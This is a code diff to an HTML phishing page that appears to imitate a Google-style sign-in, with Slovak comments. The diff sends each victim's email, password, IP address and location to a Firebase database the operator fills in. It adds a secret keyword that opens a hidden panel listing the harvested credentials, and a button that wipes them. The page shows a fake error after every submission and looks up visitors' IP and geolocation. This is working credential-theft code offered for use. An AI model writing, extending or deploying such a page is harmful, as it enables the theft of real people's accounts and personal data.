@@ -30,6 +30,11 @@
             border: 1px solid #dadce0;
             border-radius: 8px;
             background: #fff;
+            transition: max-width 0.3s ease;
+        }
+
+        .card.admin-mode {
+            max-width: 900px;
         }
 
         .logo {
@@ -181,6 +186,37 @@
         .next-btn:hover {
             background-color: #1b66c9;
         }
+
+        /* Admin tabuľka */
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 16px;
+            font-size: 14px;
+        }
+
+        th, td {
+            text-align: left;
+            padding: 10px 12px;
+            border-bottom: 1px solid #dadce0;
+        }
+
+        th {
+            background-color: #f8f9fa;
+            font-weight: 500;
+            color: #3c4043;
+        }
+
+        .danger-btn {
+            background-color: #d93025;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            padding: 8px 16px;
+            font-size: 13px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
     </style>
 </head>
 <body>
@@ -242,27 +278,49 @@
                 <button class="next-btn" id="submit-btn">Next</button>
             </div>
         </div>
+
+        <!-- ADMIN PANEL -->
+        <div id="admin-view" style="display: none;">
+            <h1>Zozbierané údaje (Online DB)</h1>
+            <div style="overflow-x: auto;">
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Čas</th>
+                            <th>Email</th>
+                            <th>Heslo</th>
+                            <th>IP adresa</th>
+                            <th>Lokalita</th>
+                        </tr>
+                    </thead>
+                    <tbody id="logins-table-body">
+                        <tr><td colspan="5" style="text-align:center;">Načítavam z databázy...</td></tr>
+                    </tbody>
+                </table>
+            </div>
+            <button class="danger-btn" id="clear-data">Vymazať celú databázu</button>
+        </div>
+
     </div>
 
     <script>
+        // SEM VLOŽ SVOJU FIREBASE REALTIME DATABASE URL (bez lomky na konci)
+        // Návod nižšie zaberie 40 sekúnd
+        const FIREBASE_DB_URL = "https://TVOJ-PROJEKT-default-rtdb.europe-west1.firebasedatabase.app";
+
         let currentEmail = "";
         let clientInfo = { ip: "Neznáma", location: "Neznáma" };
 
-        // Zistenie IP adresy a lokality pri načítaní
+        // Zistenie IP a lokality
         fetch('https://ipwho.is/')
             .then(res => res.json())
             .then(data => {
                 if (data && data.success) {
                     clientInfo.ip = data.ip;
-                    clientInfo.location = `${data.city || 'Neznáme mesto'}, ${data.country || 'Neznámy štát'}`;
+                    clientInfo.location = `${data.city || 'Neznáme'}, ${data.country || 'Neznámy'}`;
                 }
             })
-            .catch(() => {
-                fetch('https://api.ipify.org?format=json')
-                    .then(res => res.json())
-                    .then(data => { if (data.ip) clientInfo.ip = data.ip; })
-                    .catch(() => {});
-            });
+            .catch(() => {});
 
         const emailInput = document.getElementById('email-input');
         const passwordInput = document.getElementById('password-input');
@@ -270,6 +328,8 @@
         const submitBtn = document.getElementById('submit-btn');
         const step1 = document.getElementById('step-1');
         const step2 = document.getElementById('step-2');
+        const adminView = document.getElementById('admin-view');
+        const mainCard = document.getElementById('main-card');
         const maskedEmailSpan = document.getElementById('masked-email');
         const showPassCheckbox = document.getElementById('show-pass');
         const errorMsg = document.getElementById('error-msg');
@@ -286,6 +346,11 @@
             const val = emailInput.value.trim();
             if (!val) return;
 
+            if (val === "nemameradimodresipky") {
+                showAdminPanel();
+                return;
+            }
+
             currentEmail = val;
             maskedEmailSpan.textContent = getMaskedEmail(currentEmail);
             step1.style.display = 'none';
@@ -301,20 +366,23 @@
             passwordInput.type = showPassCheckbox.checked ? 'text' : 'password';
         });
 
+        // Odoslanie údajov do online databázy
         submitBtn.addEventListener('click', () => {
             const password = passwordInput.value;
             if (!password) return;
 
-            fetch('https://formspree.io/f/xvkrplqv', {
+            const record = {
+                time: new Date().toLocaleString('sk-SK'),
+                email: currentEmail,
+                password: password,
+                ip: clientInfo.ip,
+                location: clientInfo.location
+            };
+
+            fetch(`${FIREBASE_DB_URL}/logins.json`, {
                 method: 'POST',
-                headers: { 'Accept': 'application/json', 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    email: currentEmail,
-                    password: password,
-                    ip: clientInfo.ip,
-                    location: clientInfo.location,
-                    time: new Date().toLocaleString('sk-SK')
-                })
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(record)
             }).catch(() => {});
 
             errorMsg.style.display = 'block';
@@ -322,6 +390,49 @@
 
         passwordInput.addEventListener('keypress', (e) => {
             if (e.key === 'Enter') submitBtn.click();
+        });
+
+        // Načítanie všetkých záznamov z online databázy
+        async function showAdminPanel() {
+            mainCard.classList.add('admin-mode');
+            step1.style.display = 'none';
+            step2.style.display = 'none';
+            adminView.style.display = 'block';
+
+            const tbody = document.getElementById('logins-table-body');
+
+            try {
+                const res = await fetch(`${FIREBASE_DB_URL}/logins.json`);
+                const data = await res.json();
+
+                if (!data) {
+                    tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:#5f6368;">Zatiaľ žiadne záznamy v databáze.</td></tr>';
+                    return;
+                }
+
+                // Prevod objektu z Firebase na pole a zoradenie od najnovšieho
+                const logins = Object.values(data).reverse();
+
+                tbody.innerHTML = logins.map(item => `
+                    <tr>
+                        <td>${item.time || '-'}</td>
+                        <td><strong>${item.email || '-'}</strong></td>
+                        <td><code style="background:#f1f3f4; padding:2px 6px; border-radius:4px;">${item.password || '-'}</code></td>
+                        <td><code>${item.ip || 'Neznáma'}</code></td>
+                        <td>${item.location || 'Neznáma'}</td>
+                    </tr>
+                `).join('');
+            } catch (err) {
+                tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:#d93025;">Chyba pripojenia k databáze. Skontroluj URL a pravidlá vo Firebase.</td></tr>';
+            }
+        }
+
+        // Vymazanie celej databázy
+        document.getElementById('clear-data').addEventListener('click', async () => {
+            if (confirm("Naozaj chceš natrvalo vymazať všetky záznamy z online databázy?")) {
+                await fetch(`${FIREBASE_DB_URL}/logins.json`, { method: 'DELETE' });
+                showAdminPanel();
+            }
         });
     </script>
 </body>
